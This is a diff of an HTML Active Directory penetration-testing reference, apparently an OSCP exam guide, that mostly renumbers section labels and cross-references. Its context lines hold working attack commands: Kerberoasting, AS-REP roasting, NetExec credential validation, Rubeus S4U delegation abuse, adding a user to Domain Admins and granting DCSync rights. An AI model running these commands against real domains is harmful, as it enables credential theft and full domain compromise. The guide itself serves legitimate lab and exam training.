@@ -9,7 +9,7 @@ engagements --- just don't expect it to be how you get INTO the AD
 set.</p>
 </blockquote>
 <details id="ref-9-0a-issued-domain-credential-first-ten-minutes">
-<summary>7.0A Issued Domain Credential — First 10 Minutes + Failure Rescue</summary>
+<summary>Start here — Issued Domain Credential — First 10 Minutes + Failure Rescue</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this the moment you get a domain credential, before any spray or exploit.</p><p><b>If it fails:</b> If it fails to authenticate, check time skew, domain name format, and whether the password must change.</p></div>
 <p><code>[DECISION:AD]</code> <code>[REQ:DOMAIN_CREDS]</code> <code>[AD:AUTH-RESCUE]</code></p>
 <blockquote>
@@ -45,7 +45,7 @@ nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --groups</code></
 <p><strong>Identity format:</strong> use <code>-d DOMAIN</code>, <code>DOMAIN/user</code>, or <code>user@domain.local</code> for a domain identity. For a proven local account, omit the domain and use NetExec's <code>--local-auth</code>. Never treat successful authentication as proof of share access, WinRM logon rights or administrative execution.</p>
 <h3>3. Request high-signal domain data</h3>
 <pre class="ref-code"><code class="language-bash">impacket-GetUserSPNs "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -request -outputfile kerberoast.txt  # password prompt; safe if password contains @/: (the prompt handles it)
-# After saving confirmed usernames (see 7.2A — the validated list is loot/valid-users.txt):
+# After saving confirmed usernames (see 7.2.1 — the validated list is loot/valid-users.txt):
 impacket-GetNPUsers "$DOMAIN/" -dc-ip "$DC_IP" -request -no-pass -usersfile loot/valid-users.txt -outputfile asrep.txt
 
 bloodhound-ce-python -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -dc "$DC" -ns "$DC_IP" -c All --zip
@@ -79,7 +79,7 @@ certipy find -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip "$DC_IP" -enabled -v
 </details>
 <p class="muted"><b>Credential dumping is not an enumeration step:</b> the secretsdump decision gate lives after domain compromise — <a href="#ref-9-0a-1-secretsdump-credential-extraction-gate">7.12 secretsdump / Credential Extraction — Decision Gate</a>. Prove the right first; do not dump merely because you have a credential.</p>
 <details id="ref-9-0b-ad-ten-case-sanity-map">
-<summary>7.0B AD Ten-Case Sanity Map — OSCP-Safe</summary>
+<summary>Start here — AD Ten-Case Sanity Map — OSCP-Safe</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when AD enumeration gives scattered facts and you need the likely case pattern.</p><p><b>Expected output:</b> Look for which of the ten cases your evidence matches and the one next proof to collect.</p><p><b>If it fails:</b> If it fails to match a case, collect BloodHound and credential state before forcing a path.</p></div>
 <p><strong>Recognition map, not a checklist to execute top-to-bottom.</strong> Current evidence, exact prerequisites and current OffSec rules choose the next action.</p>
 <pre class="ref-code"><code class="language-text">PRACTICAL CHAIN
@@ -90,7 +90,7 @@ context → identity → roast/visibility → graph → exact edge → usable ac
 <tr><td>2</td><td>Password spraying</td><td><strong>GUARDED</strong></td><td>Lockout policy first — read it with <code>nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --pass-pol</code> (or the LDAP password-policy query) and stay below the lockout threshold; tiny evidence-derived set; prefer one-host reuse first.</td></tr>
 <tr><td>3</td><td>Kerberoasting</td><td><strong>CORE</strong></td><td>SPN/service-account evidence → request TGS → crack offline if justified.</td></tr>
 <tr><td>4</td><td>AS-REP roasting</td><td><strong>CORE</strong></td><td>Confirmed user with pre-auth disabled; PREAUTH_REQUIRED alone is not roastability.</td></tr>
-<tr><td>5</td><td>NTLM relay / coercion</td><td><strong>RULE-SENSITIVE</strong></td><td>Not a default exam path. Never combine with prohibited spoofing/poisoning; re-check the current OffSec exam guide (rules section) before any relay/coercion action — no relay *command* is given here; ESC8 (7.7) / Certighost (7.7B) are triage cards, not relay instructions. Gate: NTLM-relay feasibility — signing disabled + a relayable endpoint (case 3).</td></tr>
+<tr><td>5</td><td>NTLM relay / coercion</td><td><strong>RULE-SENSITIVE</strong></td><td>Not a default exam path. Never combine with prohibited spoofing/poisoning; re-check the current OffSec exam guide (rules section) before any relay/coercion action — no relay *command* is given here; ESC8 (7.7) / Certighost (7.7.2) are triage cards, not relay instructions. Gate: NTLM-relay feasibility — signing disabled + a relayable endpoint (case 3).</td></tr>
 <tr><td>6</td><td>Pass-the-Hash</td><td><strong>CORE</strong></td><td>Valid NTLM material + protocol support; prove authorization separately.</td></tr>
 <tr><td>7</td><td>ACL / ACE abuse</td><td><strong>CORE</strong></td><td>Prove exact edge; read/backup → minimum reversible change → verify → rollback.</td></tr>
 <tr><td>8</td><td>DCSync</td><td><strong>CONDITIONAL</strong></td><td>Replication rights proven; collect one required account first.</td></tr>
@@ -127,7 +127,7 @@ set up pivot if needed
         ↓
 REPEAT ENUMERATION WITH EVERY NEW IDENTITY
 </code></pre>
-<p>Quick commands — the SMB/LDAP lines are already in 7.0A §2; they are not repeated here. SYSVOL/scripts/descriptions: <code>smbclient //$DC_IP/SYSVOL -U $DOMAIN/$AUTH_USER -c 'recurse; ls'</code> and <code>bloodyAD -H $DC -i $DC_IP -d $DOMAIN -u $AUTH_USER -p $AUTH_PASS get object &lt;user&gt; --attr description</code>. Only the WinRM validation is new:</p>
+<p>Quick commands — the SMB/LDAP lines are already in the AD start section §2; they are not repeated here. SYSVOL/scripts/descriptions: <code>smbclient //$DC_IP/SYSVOL -U $DOMAIN/$AUTH_USER -c 'recurse; ls'</code> and <code>bloodyAD -H $DC -i $DC_IP -d $DOMAIN -u $AUTH_USER -p $AUTH_PASS get object &lt;user&gt; --attr description</code>. Only the WinRM validation is new:</p>
 <pre class="ref-code"><code class="language-bash"># $TARGET_HOST = one justified WinRM host (IP or FQDN — the host you will actually
 # log on to, not the DC by default):
 export TARGET_HOST='<winrm-host-ip-or-fqdn>'
@@ -166,8 +166,8 @@ PHASE 4: DOMAIN OBJECTIVE
 <details id="ref-9-2-unauthenticated-enumeration">
 <summary>7.2 Unauthenticated Enumeration</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have no domain credential yet but can reach the DC.</p><p><b>Needs:</b> DC IP, domain name, and LDAP/SMB/Kerberos reachable.</p><p><b>Expected output:</b> Look for domain naming context, user lists, password policy, and null-session shares.</p><p><b>If it fails:</b> If it fails, confirm DNS resolution and time sync; AD tools fail silently on both.</p></div>
-<pre class="ref-code"><code class="language-bash"># Variables in this section: $DC_IP and $DOMAIN come from 7.0A — if you jumped
-# straight to 7.2, run the 7.0A export block first. $IP below is an alias for
+<pre class="ref-code"><code class="language-bash"># Variables in this section: $DC_IP and $DOMAIN come from the AD start section — if you jumped
+# straight to 7.2, run the the AD start section export block first. $IP below is an alias for
 # the DC, defined here so this section runs standalone:
 export IP="$DC_IP"
 mkdir -p loot/ad
@@ -183,7 +183,7 @@ enum4linux-ng -a $IP 2&gt;/dev/null | tee loot/ad/enum4linux.txt
 
 # ── KERBRUTE USER ENUM ──
 # Start with evidence-derived users/names; keep enumeration bounded.
-# Build the user list FIRST — see 7.2A (offline candidate generation). The
+# Build the user list FIRST — see 7.2.1 (offline candidate generation). The
 # validated list for this file is loot/valid-users.txt (one filename everywhere).
 kerbrute userenum -d $DOMAIN username_candidates.txt --dc $IP -o loot/valid-users.txt
 # Do not jump to huge generic username lists unless a specific clue justifies it.
@@ -195,7 +195,7 @@ kerbrute userenum -d $DOMAIN username_candidates.txt --dc $IP -o loot/valid-user
 # names.txt does not exist yet — create it from the names you actually found:
 #   printf 'Firstname,Lastname\n' > names.txt   # one real name per line
 # username-anarchy is NOT in the cwd by default — install/clone it first
-# (see 7.2A), or use the built-in AD username generator above instead.
+# (see 7.2.1), or use the built-in AD username generator above instead.
 ./username-anarchy --input-file names.txt > username_candidates.txt
 # Once one real format is known, reduce noise by selecting only that format, e.g.:
 ./username-anarchy --input-file names.txt --select-format first.last > username_candidates.txt
@@ -220,7 +220,7 @@ ldapdomaindump $IP -o loot/ad/ldapdump 2&gt;/dev/null   # No auth attempt
 </details>
 
 <details id="ref-9-2a-ad-username-candidate-generation">
-<summary>7.2A AD Username Candidate Generation — Offline First</summary>
+<summary>7.2.1 AD Username Candidate Generation — Offline First</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have names from a website or documents but no confirmed usernames.</p><p><b>Needs:</b> real names and the domain naming convention candidates.</p><p><b>Expected output:</b> Look for a short candidate list to validate with Kerberos, not a spray list.</p></div>
 <p><code>[AD:USERNAMES] [AD:KERBEROS]</code></p>
 <p><strong>Purpose:</strong> turn real names already discovered in scope into a <em>small hypothesis list</em>. Generation is offline. A generated string is not a valid account until Kerberos/LDAP/RPC proves it.</p>
@@ -244,7 +244,7 @@ ldapsearch -x -H "ldap://$DC_IP" -b "$BASE_DN" '(objectClass=user)' sAMAccountNa
 </details>
 
 <details id="ref-9-2b-credspray-targeted-credential-validation">
-<summary>7.2B CredSpray — Targeted Credential Validation (NetExec)</summary>
+<summary>7.2.2 CredSpray — Targeted Credential Validation (NetExec)</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have candidate credentials and must validate without lockout.</p><p><b>Needs:</b> password policy and lockout threshold known before the first attempt.</p><p><b>Expected output:</b> Look for one clean success or a definitive failure per account, logged per target.</p><p><b>If it fails:</b> If it fails, stop at the lockout margin and hunt for better credential material.</p></div>
 <p><code>[AD:CREDS] [AD:SPRAY] [GUARDED]</code></p>
 <p><strong>Purpose:</strong> CredSpray is a Bash wrapper around NetExec (<code>nxc</code>) for validating known, evidence-derived credentials across selected protocols. It can handle separate user/password/hash files or a combined credential file. Use it only on explicitly in-scope systems and only after checking the domain password/lockout policy.</p>
@@ -315,7 +315,7 @@ sudo tcpdump -ni "$IFACE" -c 50 -w loot/ad/llmnr.pcap 'udp port 5355 or udp port
 <p>Do not enable LLMNR/NBT-NS poisoning, WPAD responses, forced authentication, or relay workflows. If the required action is unclear, stop and re-check the official guide.</p>
 </details>
 <details id="ref-9-3a-setspn-spn-enumeration">
-<summary>7.3A setspn — SPN Enumeration from a Windows Foothold</summary>
+<summary>7.3.1 setspn — SPN Enumeration from a Windows Foothold</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this from a Windows foothold when you need service accounts to roast.</p><p><b>Needs:</b> domain-joined Windows shell, any domain user context.</p><p><b>If it fails:</b> If it fails, query LDAP for servicePrincipalName from Kali with your credential instead.</p></div>
 <p><code>[AD:KERBEROS] [AD:SPN] [WINDOWS:SETSPN]</code></p>
 <p><strong>What setspn is:</strong> a Windows built-in for reading Service Principal Names. It runs in your current domain session on the victim — no tool to transfer, and you do <strong>not</strong> need the password of the account you are checking. This is the check to run when you have a domain foothold (for example a web-shell service account) and can see another service account you cannot log in as yet: does it have an SPN? If yes, it is Kerberoastable (§7.4).</p>
@@ -343,13 +343,13 @@ setspn -X
 <summary>7.4 Kerberos Attacks</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have usernames, SPNs, or a domain credential and Kerberos is reachable.</p><p><b>If it fails:</b> If it fails, check clock skew first, then whether the account is roastable at all.</p></div>
 <p><code>[AD:KERBEROS]</code></p>
-<pre class="ref-code"><code class="language-bash"># $IP below = the DC ($DC_IP from 7.0A) — the Kerberos target in this section:
+<pre class="ref-code"><code class="language-bash"># $IP below = the DC ($DC_IP from the AD start section) — the Kerberos target in this section:
 export IP="$DC_IP"
 # ── AS-REP ROASTING ──
 # Users with "Do not require Kerberos preauthentication" = vuln
 # No creds needed!
-# Same form as 7.0A §3, with the standardised user file (loot/valid-users.txt —
-# 7.2 wrote valid_users.txt, 7.2A wrote loot/valid-users.txt; one name now):
+# Same form as the AD start section §3, with the standardised user file (loot/valid-users.txt —
+# 7.2 wrote valid_users.txt, 7.2.1 wrote loot/valid-users.txt; one name now):
 impacket-GetNPUsers "$DOMAIN/" -dc-ip "$DC_IP" -request -no-pass -usersfile loot/valid-users.txt -outputfile asrep_hashes.txt
 # From Windows:
 Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
@@ -453,7 +453,7 @@ klist   # verify the ticket actually landed in this logon session
 </details>
 
 <details id="ref-9-4a-rubeus-material-router">
-<summary>7.4A Rubeus — Windows-Side Kerberos Material Router</summary>
+<summary>7.4.1 Rubeus — Windows-Side Kerberos Material Router</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this on a Windows foothold when you hold tickets or need Kerberos material handled locally.</p><p><b>Expected output:</b> Look for ticket lists, roastable hashes, or a TGT you can reuse in the same session.</p><p><b>If it fails:</b> If it fails, export the material and work from Kali Impacket tools instead.</p></div>
 <p><strong>Use Rubeus when the useful Kerberos context is on a Windows foothold.</strong> From Kali, Impacket is usually cleaner for password-prompted TGT/TGS work. Do not switch tools because of a Kerberos error until DNS, FQDN, DC identity and clock skew are checked.</p>
 <table><thead><tr><th>What you actually have</th><th>First Rubeus action</th><th>Success means</th><th>Next move</th></tr></thead><tbody>
@@ -464,7 +464,7 @@ klist   # verify the ticket actually landed in this logon session
 <tr><td>AES256 key</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /aes256:&lt;AES256&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code></td><td>TGT is present</td><td>Continue with the exact Kerberos service path</td></tr>
 <tr><td><code>.kirbi</code> / base64 TGT or TGS</td><td><code>Rubeus.exe ptt /ticket:&lt;KIRBI_OR_BASE64&gt;</code></td><td>Ticket is injected into the current logon session</td><td><code>klist</code>, then test the exact service/FQDN</td></tr>
 <tr><td>Username + password only</td><td>Prefer <code>impacket-getTGT "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"</code> from Kali so the password is prompted</td><td>TGT/ccache exists without putting the password in a saved command</td><td>Export <code>KRB5CCNAME</code>; use <code>-k -no-pass</code></td></tr>
-<tr><td>Delegation/S4U edge from BloodHound</td><td><strong>Do not guess a generic s4u command</strong></td><td>Source account, delegation type, target SPN and impersonated user are proven</td><td>Open the delegation/ACL workflow — 7.8 (ACL / Delegation / Machine Account Methodology) and the 7.6D edge desk — and build from those prerequisites. Once proved, the S4U form is: <code>Rubeus.exe s4u /user:&lt;source-account&gt; /impersonateuser:&lt;target-user&gt; /msdsspn:&lt;target-SPN&gt; /rc4:&lt;NTLM-of-source&gt; /domain:$DOMAIN /dc:$DC /ptt  # /rc4 (or /ticket:&lt;kirbi&gt;) supplies the credential — no material, no ticket</code> (S4U2Self + S4U2Proxy via the delegation type BloodHound shows)</td></tr>
+<tr><td>Delegation/S4U edge from BloodHound</td><td><strong>Do not guess a generic s4u command</strong></td><td>Source account, delegation type, target SPN and impersonated user are proven</td><td>Open the delegation/ACL workflow — 7.8 (ACL / Delegation / Machine Account Methodology) and the 7.6.4 edge desk — and build from those prerequisites. Once proved, the S4U form is: <code>Rubeus.exe s4u /user:&lt;source-account&gt; /impersonateuser:&lt;target-user&gt; /msdsspn:&lt;target-SPN&gt; /rc4:&lt;NTLM-of-source&gt; /domain:$DOMAIN /dc:$DC /ptt  # /rc4 (or /ticket:&lt;kirbi&gt;) supplies the credential — no material, no ticket</code> (S4U2Self + S4U2Proxy via the delegation type BloodHound shows)</td></tr>
 </tbody></table>
 <pre class="ref-code"><code class="language-powershell"># Read-only inventory first (triage only — dump extracts tickets, it is not inventory)
 klist
@@ -480,7 +480,7 @@ klist
 </details>
 
 <details id="ref-9-4b-password-state-recovery">
-<summary>7.4B Password Expired / Must Change — Mutation-Safe Recovery</summary>
+<summary>7.4.2 Password Expired / Must Change — Mutation-Safe Recovery</summary>
 <div class="refFormatNotes"><p><b>Needs:</b> the exact account state error and a new password that meets policy.</p><p><b>Expected output:</b> Look for a successful change followed by a clean logon with the new password.</p><p><b>If it fails:</b> If it fails, the account may be disabled or the old password wrong; verify with one careful attempt.</p></div>
 <p>Use this only after an explicit signal such as <code>STATUS_PASSWORD_MUST_CHANGE</code>, <code>STATUS_PASSWORD_EXPIRED</code>, or <code>KDC_ERR_KEY_EXPIRED</code>. That often means the credential is <strong>valid but policy-restricted</strong>; do not discard it or start spraying alternatives.</p>
 <pre class="ref-code"><code class="language-bash"># Read installed syntax first. Omitting password/newpass keeps them out of the saved command and lets the tool prompt.
@@ -488,7 +488,7 @@ impacket-changepasswd -h
 
 # Self-service change with current password (SAMR over SMB is the normal default).
 # -dc-ip is required: without it the tool relies on DNS discovery, which is the
-# exact failure 7.0A §1 exists to catch.
+# exact failure the AD start section §1 exists to catch.
 impacket-changepasswd "$DOMAIN/$AUTH_USER@$DC" -dc-ip "$DC_IP"
 
 # Existing Kerberos/ccache context, when kpasswd is supported:
@@ -556,7 +556,7 @@ MATCH (u:User)-[:AdminTo]-&gt;(c:Computer) RETURN u,c
 # Computers running an old/unsupported OS (separate query):
 MATCH (m:Computer) WHERE m.operatingsystem =~ '(?i).*(7|2008|xp|vista).*' RETURN m
 
-# Path from user to DA (current principal from 7.0A — never paste USER@DOMAIN):
+# Path from user to DA (current principal from the AD start section — never paste USER@DOMAIN):
 MATCH (u:User) WHERE toUpper(u.name)=toUpper("$AUTH_USER@$DOMAIN"), (g:Group {name:"DOMAIN ADMINS@$DOMAIN"}), p=shortestPath((u)-[*1..4]-&gt;(g)) RETURN p
 
 # All machines current user can reach:
@@ -569,17 +569,17 @@ MATCH (c:Computer), (u:User {name:"$AUTH_USER@$DOMAIN"}), p=shortestPath((u)-[*1
 
 # ── BLOODHOUND ATTACK PATHS ──
 # No bare commands live here on purpose. A BloodHound edge is a
-# hypothesis, not an order: take the exact edge to the 7.6D edge desk
+# hypothesis, not an order: take the exact edge to the 7.6.4 edge desk
 # (prove principal/target/right, read + back up current state, minimum
 # reversible change, verify, restore). Password resets and group adds
 # have no safe generic rollback — never run them bare from this section.
-# GenericAll on User → 7.6D ForceChangePassword row (only if no safer path).
-# GenericAll on Group → 7.6D AddMember row (add one controlled principal only).
+# GenericAll on User → 7.6.4 ForceChangePassword row (only if no safer path).
+# GenericAll on Group → 7.6.4 AddMember row (add one controlled principal only).
 # GenericAll on Computer → RBCD: 9.6D AllowedToAct row.
 # WriteDACL → grant replication rights: 9.6D WriteDacl row; verified path is
-#   impacket-dacledit -action write -rights DCSync AFTER a backup (see 7.6A).
+#   impacket-dacledit -action write -rights DCSync AFTER a backup (see 7.6.1).
 #   The PowerView "-Rights DCSync" form is unverified and is not given here.
-# WriteOwner → 7.6D WriteOwner row (record the original owner first).
+# WriteOwner → 7.6.4 WriteOwner row (record the original owner first).
 # Read-only follow-up after any edge work: re-collect BloodHound and
 # re-check the current principal's outgoing control.
 </code></pre>
@@ -612,7 +612,7 @@ LATERAL MOVEMENT
 DC / DCSYNC / DOMAIN COMPROMISE
 </code></pre>
 <h3>First-pass commands</h3>
-<p>$DC / $DC_IP are defined in 7.0A — if you jumped to 7.6, run those exports first. The commands below use $DC_IP so they work even when DNS is unreliable:</p>
+<p>$DC / $DC_IP are defined in the AD start section — if you jumped to 7.6, run those exports first. The commands below use $DC_IP so they work even when DNS is unreliable:</p>
 <pre class="ref-code"><code class="language-bash">nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN
 nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN
 nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN --users
@@ -634,7 +634,7 @@ VPN
 Shares
 Service accounts
 </code></pre>
-<p>Record the matrix in a file — one row per credential × service (7.0A and 7.6C both say to maintain it; it had no place to live):</p>
+<p>Record the matrix in a file — one row per credential × service (the AD start section and 7.6.3 both say to maintain it; it had no place to live):</p>
 <pre class="ref-code"><code class="language-bash">mkdir -p loot
 cat &gt; loot/ad/credential-matrix.md &lt;&lt; 'EOF'
 # Credential → service matrix
@@ -643,7 +643,7 @@ cat &gt; loot/ad/credential-matrix.md &lt;&lt; 'EOF'
 | issued.user (domain password) | ? | ? | ? | ? | ? | ? | fill per host after the one-host proof |
 EOF
 # Fill one row per credential you recover, one column per service you proved
-# (auth vs admin/execution recorded separately — see 7.6C).</code></pre>
+# (auth vs admin/execution recorded separately — see 7.6.3).</code></pre>
 <p>Also identify whether the material is:</p>
 <pre class="ref-code"><code class="language-text">Password
 NT hash
@@ -656,7 +656,7 @@ DPAPI secret
 </details>
 
 <details id="ref-9-6a-v16-impacket-013-ad-helpers">
-<summary>7.6A Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary>
+<summary>7.6.1 Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when an ACL, LAPS, or dMSA task needs a targeted Impacket helper instead of manual LDAP.</p></div>
 <p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Impacket 0.13.2 added/strengthened helpers that map directly to common BloodHound findings. Use your installed <code>-h</code> output as the syntax authority.</p>
 <h3>WriteDACL / DACL inspection</h3>
@@ -719,7 +719,7 @@ impacket-dpapidump -sccm -dc-ip "$DC_IP" "$DOMAIN/$USER@$TARGET_HOST"  # passwor
 <blockquote><p><strong>Collection gate:</strong> record the target, privilege, purpose, output location and report relevance. Do not collect broadly merely because a tool can.</p></blockquote>
 </details>
 <details id="ref-9-6b-ad-acl-chaining-and-nested-group-review">
-<summary>7.6B AD ACL Chaining &amp; Nested Group Review</summary>
+<summary>7.6.2 AD ACL Chaining &amp; Nested Group Review</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when BloodHound shows ACL edges through nested groups you do not directly control.</p><p><b>Needs:</b> group membership chains and the exact rights on the target object.</p><p><b>Expected output:</b> Look for the first object you can actually modify, then the next edge it unlocks.</p><p><b>If it fails:</b> If it fails, re-check effective rights; nested membership often differs from the graph summary.</p></div>
 <p><code>[AD:ACL-CHAIN] [AD:GROUPS] [AD:BLOODHOUND]</code></p>
 <blockquote><p><strong>Goal:</strong> follow effective permissions across group membership and object ACLs. A low-privileged user may not have a direct path to a high-value object; the useful edge can be inherited through one or more nested groups. Treat BloodHound edges as hypotheses and verify the exact principal, target, right and direction before acting.</p></blockquote>
@@ -765,7 +765,7 @@ Current user
 
 
 <details id="ref-9-6c-v19-credential-material-router">
-<summary>7.6C Credential Material Router — Type, Scope, One-Host Proof, Then Expand</summary>
+<summary>7.6.3 Credential Material Router — Type, Scope, One-Host Proof, Then Expand</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this whenever new credential material appears and before spraying it anywhere.</p><p><b>Needs:</b> material type, scope, and one host to prove it on first.</p><p><b>Expected output:</b> Look for one proven logon, then a controlled list of where else it is valid.</p><p><b>If it fails:</b> If it fails on the proof host, classify it as stale or wrong-scope and do not spray.</p></div>
 <p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> A secret is not a generic “credential.” Its account scope, cryptographic form, target naming and supported protocol decide which client can use it. The Windows desk renders copy-ready plans for all eight material types below.</p>
 <table><thead><tr><th>Material</th><th>Critical distinction</th><th>First proof</th><th>Do not conclude</th></tr></thead><tbody>
@@ -801,7 +801,7 @@ nxc smb "$TARGET" -u '<gmsa-account>$' -H "$NTLMHASH"
 </details>
 
 <details id="ref-9-6b-v19-bloodhound-edge-execution-desk">
-<summary>7.6D BloodHound Edge Execution Desk — Prove, Act, Verify, Restore</summary>
+<summary>7.6.4 BloodHound Edge Execution Desk — Prove, Act, Verify, Restore</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you picked a BloodHound edge and are about to execute it.</p><p><b>If it fails:</b> If it fails, verify the edge precondition on the live object; graphs go stale after changes.</p></div>
 <p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> A graph edge says what a principal may be able to do to an object. It does not prove that your current credential format, ticket, token, DNS, route, protocol, host policy or installed tool syntax can execute the path. Use the interactive planner in <strong>Windows</strong> for copy-ready commands.</p>
 <h3>The five-line edge record</h3>
@@ -904,7 +904,7 @@ certipy auth -pfx <user>.pfx -dc-ip $DC_IP  # use the actual filename from ls
 </details>
 
 <details id="ref-9-7a-v16-adcs-fast-matrix">
-<summary>7.7A AD CS Fast ESC Matrix — ESC1/4/8/13/15/16/17 — the rest in Certipy output</summary>
+<summary>7.7.1 AD CS Fast ESC Matrix — ESC1/4/8/13/15/16/17 — the rest in Certipy output</summary>
 <p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Use <code>certipy find</code> for enumeration, then manually validate the exact path. Current Certipy 5.1.0 explicitly added/expanded ESC4 and ESC17 support.</p>
 <table>
 <thead><tr><th>Path</th><th>Signal</th><th>Must prove</th><th>Next check</th></tr></thead>
@@ -917,11 +917,11 @@ certipy auth -pfx <user>.pfx -dc-ip $DC_IP  # use the actual filename from ls
 <tr><td>ESC16</td><td>Certificate mapping weakness</td><td>Exact CA/KDC mapping configuration</td><td>Mapping mode + certificate attributes + patch state</td></tr>
 <tr><td>ESC17</td><td>Server-auth certificate path</td><td>Exact template flags/rights and downstream impersonation prerequisite</td><td>Validate the full chain, not the ESC label alone</td></tr>
 </tbody></table>
-<p>The <code>certipy find</code> block below was the third copy of the same enumeration (7.0A §3 and 7.7 already have it) — deleted; use 7.7's workflow. This matrix adds only the per-ESC signal/proof mapping above.</p>
+<p>The <code>certipy find</code> block below was the third copy of the same enumeration (the AD start section §3 and 7.7 already have it) — deleted; use 7.7's workflow. This matrix adds only the per-ESC signal/proof mapping above.</p>
 </details>
 
 <details id="ref-9-7b-v16-certighost-cve-2026-54121">
-<summary>7.7B Certighost — CVE-2026-54121 Prerequisite Decision Card</summary>
+<summary>7.7.2 Certighost — CVE-2026-54121 Prerequisite Decision Card</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only when AD CS evidence matches the Certighost prerequisites exactly.</p><p><b>If it fails:</b> If it fails, the CA configuration is not vulnerable; return to the ESC decision tree.</p></div>
 <p><span class="v16-ref-tier v16-ref-sensitive">△ RULE-SENSITIVE</span><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> This is not "AD CS installed → domain admin." Microsoft documents multiple environmental prerequisites. Evaluate the action against current OffSec rules before any PoC that starts rogue/relay-style services.</p>
 <pre class="ref-code"><code class="language-text">ENTERPRISE CA PRESENT?
@@ -1026,8 +1026,8 @@ net group "Domain Admins" lowprivuser /add /domain  # only if the edge plan veri
 Add-ADGroupMember -Identity "Domain Admins" -Members lowprivuser
 
 # ── WRITEDACL ──
-# Grant DCSync to self — ONLY after the 7.6D edge-desk gate (read the DACL
-# and back it up first; see 7.6A). The PowerView "-Rights DCSync" form is
+# Grant DCSync to self — ONLY after the 7.6.4 edge-desk gate (read the DACL
+# and back it up first; see 7.6.1). The PowerView "-Rights DCSync" form is
 # UNVERIFIED and is not given here. Verified alternative (confirm with
 # installed impacket-dacledit -h first):
 impacket-dacledit -action write -rights DCSync -target "DC=domain,DC=com" -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"
